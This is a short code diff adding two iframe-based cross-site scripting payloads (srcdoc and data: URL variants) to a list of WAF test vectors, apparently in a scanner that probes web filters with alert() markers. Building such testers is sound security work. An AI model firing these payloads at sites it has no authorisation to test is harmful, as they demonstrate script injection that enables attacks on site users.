@@ -1168,6 +1168,8 @@ _WAF_BASE_VECTORS = [
     "<select autofocus onfocus=alert('__M__')></select>",
     "<button autofocus onfocus=alert('__M__')>x</button>",
     "<body onload=alert('__M__')></body>",
+    "<iframe srcdoc=\"<script>alert('__M__')</script>\"></iframe>",
+    "<iframe src=\"data:text/html,<script>alert('__M__')</script>\"></iframe>",
 ]
 
 _WAF_CALL = "alert('__M__')"
